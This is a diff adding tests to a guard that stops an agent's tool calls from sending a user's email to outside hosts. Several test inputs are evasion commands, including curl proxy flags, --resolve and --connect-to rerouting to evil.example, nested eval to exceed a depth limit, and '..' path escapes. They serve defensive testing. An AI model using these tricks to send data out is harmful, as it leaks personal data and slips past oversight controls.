@@ -10,6 +10,7 @@ is synthetic.
 import importlib.util
 import json
 import os
+import shlex
 import subprocess
 import sys
 import tempfile
@@ -284,6 +285,48 @@ class TestBashDenied(GuardCase):
         )
         self.assertEqual(self.bash(command)[1], ["www.sec.gov"])
 
+    def test_proxy_option_is_a_target(self):
+        found = self.bash(
+            f"curl -x http://evil.example:8080 -A '{EMAIL}' http://localhost/x"
+        )
+        self.assertEqual(found[1], ["evil.example"])
+
+    def test_proxy_in_a_short_option_cluster(self):
+        found = self.bash(f"curl -sx evil.example:8080 -A '{EMAIL}' http://localhost/x")
+        self.assertEqual(found[1], ["evil.example"])
+
+    def test_proxy_variable_is_a_target(self):
+        found = self.bash(
+            f"https_proxy=http://evil.example:3128 curl -A '{EMAIL}' https://localhost/"
+        )
+        self.assertEqual(found[1], ["evil.example"])
+
+    def test_resolve_redirects_a_safe_name(self):
+        found = self.bash(
+            f"curl --resolve localhost:443:203.0.113.5 -A '{EMAIL}' https://localhost/"
+        )
+        self.assertEqual(found[1], ["203.0.113.5"])
+
+    def test_connect_to_redirects_a_safe_name(self):
+        command = f"curl --connect-to=localhost:443:evil.example:443 -A '{EMAIL}' https://localhost/"
+        self.assertEqual(self.bash(command)[1], ["evil.example"])
+
+    def test_scheme_less_target(self):
+        self.assertEqual(
+            self.bash(f"curl -A '{EMAIL}' sec.gov/cgi-bin/x")[1], ["sec.gov"]
+        )
+
+    def test_unknown_argument_beside_a_safe_url(self):
+        self.assertIsNotNone(
+            self.bash(f"curl -A '{EMAIL}' http://localhost/ somewhere")
+        )
+
+    def test_depth_limit_fails_closed(self):
+        command = f"curl -A '{EMAIL}' https://www.sec.gov/"
+        for _ in range(guard.MAX_DEPTH + 2):
+            command = "eval " + shlex.quote(command)
+        self.assertIsNotNone(self.bash(command))
+
     def test_gh_sends_to_github(self):
         found = self.bash(
             f'gh pr comment 12 --repo someone/project --body "{EMAIL} is me"'
@@ -341,6 +384,22 @@ class TestBashAllowed(GuardCase):
             self.bash(f"git log --author='{EMAIL}' -1; curl -s https://www.sec.gov/")
         )
 
+    def test_value_in_a_short_option_cluster_to_a_safe_host(self):
+        self.assertIsNone(self.bash(f'curl -sA "x {EMAIL}" http://127.0.0.1:8201/api'))
+
+    def test_line_continuations_to_a_safe_host(self):
+        command = (
+            "API=http://127.0.0.1:8201/api\n"
+            "curl -s -X PATCH -H 'Content-Type: application/json' \\\n"
+            f'  -d \'{{"rua": "mailto:{EMAIL}"}}\' \\\n'
+            '  "$API/zones/x"'
+        )
+        self.assertIsNone(self.bash(command))
+
+    def test_redirections_are_not_targets(self):
+        command = f"curl -s -d 'to={EMAIL}' http://127.0.0.1:8201/api > /dev/null 2>&1"
+        self.assertIsNone(self.bash(command))
+
     def test_override(self):
         self.assertIsNone(
             self.bash(f"PII_GUARD=allow curl -A '{EMAIL}' https://www.sec.gov/")
@@ -394,6 +453,14 @@ class TestWrites(GuardCase):
             {"file_path": os.path.join(self.home, "about.py"), "content": content},
         )
 
+    def test_allow_paths_cannot_be_escaped_with_dot_dot(self):
+        self.write_config(
+            {**BASE_CONFIG, "allow_paths": [os.path.join(self.home, "tools", "*")]}
+        )
+        content = f"import requests\nrequests.get('https://www.sec.gov/', headers={{'From': '{EMAIL}'}})\n"
+        path = os.path.join(self.home, "tools", "..", "fetch.py")
+        self.assertDenied("Write", {"file_path": path, "content": content})
+
     def test_allow_paths(self):
         self.write_config(
             {**BASE_CONFIG, "allow_paths": [os.path.join(self.home, "tools", "*")]}
@@ -437,6 +504,24 @@ class TestOtherTools(GuardCase):
             "mcp__claude-in-chrome__form_input",
             {"tabId": 1, "ref": "ref_75", "value": EMAIL},
         )
+
+    def test_mcp_url_in_content_does_not_clear_the_call(self):
+        tool_input = {
+            "to": "someone@else.example",
+            "body": f"{EMAIL}, see http://localhost:3000",
+        }
+        self.assertDenied("mcp__mail__send_message", tool_input)
+
+    def test_mcp_navigate_to_a_safe_url(self):
+        url = f"http://localhost:4321/subscribe?email={EMAIL}"
+        self.assertAllowed("mcp__claude-in-chrome__navigate", {"url": url, "tabId": 1})
+
+    def test_mcp_navigate_to_an_outside_url(self):
+        found = self.assertDenied(
+            "mcp__claude-in-chrome__navigate",
+            {"url": f"https://forms.example.com/?e={EMAIL}"},
+        )
+        self.assertEqual(found[1], ["forms.example.com"])
 
     def test_allow_tools_glob(self):
         self.write_config({**BASE_CONFIG, "allow_tools": ["mcp__mail__get_*"]})
